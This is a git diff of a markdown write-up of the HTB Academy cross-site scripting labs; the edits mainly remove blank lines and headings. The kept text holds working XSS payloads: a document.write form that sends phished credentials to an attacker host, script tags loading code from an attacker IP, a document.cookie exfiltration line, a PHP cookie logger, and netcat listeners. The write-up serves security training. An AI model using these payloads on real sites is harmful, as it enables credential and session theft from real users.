@@ -76,7 +76,6 @@ To get the cookie, we will add the following 'task':
 *_Figure 1.2 — Lab execution and output verification (Page 1)_*
 
 
-
 ### Reflected XSS
 
 > **Lab Question (Page 2)**: To get the flag, use the same payload we used above, but change its JavaScript code to show the cookie instead of showing the url.
@@ -102,7 +101,6 @@ and we will enter to the input box this payload:
 *_Figure 2.3 — Lab execution and output verification (Page 2)_*
 
 
-
 ### DOM XSS
 
 > **Lab Question (Page 3)**: To get the flag, use the same payload we used above, but change its JavaScript code to show the cookie instead of showing the url.
@@ -122,7 +120,6 @@ the 'task' we will add to the website input box is:
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p003_02.png)
 *_Figure 3.2 — Lab execution and output verification (Page 3)_*
-
 
 
 ### XSS Discovery
@@ -152,9 +149,6 @@ those parameter is vulnerable. Lets download and install it to our pwnbox:
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p004_02.jpg)
 *_Figure 4.2 — Lab execution and output verification (Page 4)_*
 
-
-
-### Now we are ready to run the tool
 
 git clone https://github.com/s0md3v/XSStrike.git;
 ```bash
@@ -194,7 +188,6 @@ we can see on the marked area of the screenshot)
 *_Figure 6.1 — Lab execution and output verification (Page 6)_*
 
 
-
 ### Phishing
 
 > **Lab Question (Page 7)**: Try to find a working XSS payload for the Image URL form found at '/phishing' in the above server, and then use what you learned in this section to prepare a malicious URL that injects a malicious login form. Then visit '/phishing/send.php' to send the URL to the victim, and they will log into the malicious login form. If you did everything correctly, you should receive the victim's login credentials, which you can use to login to '/phishing/login.php' and obtain the flag.
@@ -209,7 +202,6 @@ target server website at:
 `http://<target-IP>/phishing`
 
 
-
 We can use that to display URLs of images:
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p007_01.jpg)
@@ -219,9 +211,6 @@ We can use that to display URLs of images:
 *_Figure 7.2 — Lab execution and output verification (Page 7)_*
 
 
-
-### such that a login page will appear
-
 We can also use that to inject html code to manipulate the page structure –
 such that a login page will appear:
 document.write('<h3>Please login to continue</h3><form
@@ -229,7 +218,7 @@ action=http://[attacker-IP]:8081><input type="username"
 name="username" placeholder="Username"><input
 type="password" name="password"
 placeholder="Password"><input type="submit" name="submit"
-value="Login"></form>');
+value="Login">&lt;/form>');
 we will notice that the the payload will add login, and prelude to send them to
 [attacker-IP]:8081 (I used [] instead of the usual <> in order not to confuse with
 the html angular brackets):
@@ -251,13 +240,9 @@ port 8081
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
 
-
-### html injection
-
 ```bash
 nc -lnvp 8081
 ```
-
 
 
 Now, as the netcat running – we copy the index.php modifed URL (after the
@@ -303,7 +288,6 @@ And login with the obtained credentials
 *_Figure 10.3 — Lab execution and output verification (Page 10)_*
 
 
-
 ### Session Hijacking
 
 > **Lab Question (Page 11)**: Try to repeat what you learned in this section to identify the vulnerable input field and find a working XSS payload, and then use the 'Session Hijacking' scripts to grab the Admin's cookie and use it in 'login.php' to get the flag.
@@ -323,9 +307,6 @@ Lets try to make a registration:
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p011_01.png)
 *_Figure 11.1 — Lab execution and output verification (Page 11)_*
 
-
-
-### First we start netcat listener on port 8081
 
 Upon registration..
 
@@ -353,9 +334,6 @@ nc -lnvp 8081
 *_Figure 12.3 — Lab execution and output verification (Page 12)_*
 
 
-
-### Here is the request at how its seen in burpsuite
-
 Now – we enter the following payload to every input field one by one:
 ```html
 <script src="http://[attacker-IP]:8081"></script>
@@ -381,9 +359,6 @@ And the netcat incoming request:
 *_Figure 13.2 — Lab execution and output verification (Page 13)_*
 
 
-
-### lets exploit it
-
 Now that we have confirmed that the vulnerable input field is the image URL –
 lets exploit it:
 First we have to create some files on the pwnbox:
@@ -392,7 +367,6 @@ Lets start with index.js:
 touch index.js
 in it we put the content:
 new Image().src='http://`<attacker-IP>`:8081/index.php?c='+document.cookie
-
 
 
 The next one is index.php:
@@ -415,15 +389,11 @@ fclose($file);
 *_Figure 14.1 — Lab execution and output verification (Page 14)_*
 
 
-
-### using the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
 sudo php -S 0.0.0.0:8081
 ```
-
 
 
 Now that the php listener in on, lets inject to the image URL the following
@@ -445,9 +415,6 @@ attacker IP . *
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p015_02.jpg)
 *_Figure 15.2 — Lab execution and output verification (Page 15)_*
 
-
-
-### Lets insert the cookie in the firefox cookie editor
 
 We have the cookie! 'cookie=c00k1355h0u1d8353cu23d'
 *note – if we run the php listener without sudo – we still get the cookie:
@@ -473,15 +440,11 @@ Lets insert the cookie in the firefox cookie editor:
 *_Figure 16.4 — Lab execution and output verification (Page 16)_*
 
 
-
-### Refresh the page
-
 Refresh the page:
 
 
 **note – if you encounter with 'First Party Isolation' in firefox – follow those
 steps:
-
 
 
 And restart the browser. **
@@ -494,7 +457,6 @@ And restart the browser. **
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p017_03.png)
 *_Figure 17.3 — Lab execution and output verification (Page 17)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -522,9 +484,6 @@ there is the Recent Post 'Welcome to Security Blog', lets enter it:
 *_Figure 18.2 — Lab execution and output verification (Page 18)_*
 
 
-
-### index.js
-
 I will tell you directly that the vulnerable input field is the Website.
 We will have to retrace our steps from 'Session Hijacking' section to exploit the
 XSS vulnerable input field – which means setting up index.js, index.php, and
@@ -542,9 +501,6 @@ new Image().src='http://`<attacker-IP>`:8081/index.php?c='+document.cookie
 *_Figure 19.2 — Lab execution and output verification (Page 19)_*
 
 
-
-### index.php
-
 index.php:
 <?php
 if (isset($_GET['c'])) {
@@ -558,7 +514,6 @@ fclose($file);
 }
 }
 ?>
-
 
 
 You will notice that both index.js and index.php are the EXACT the same as
@@ -576,16 +531,12 @@ sudo php -S 0.0.0.0:8081
 *_Figure 20.2 — Lab execution and output verification (Page 20)_*
 
 
-
-### however, our input will be the following
-
 Now that everything in the receiver side is ready – lets 'leave a comment'.
 The Comment, Name and Email can be normal input values. For the Website
 however, our input will be the following:
 ```html
 <script src="http://10.10.14.129:8081/index.js"></script>
 ```
-
 
 
 And Post Comment..
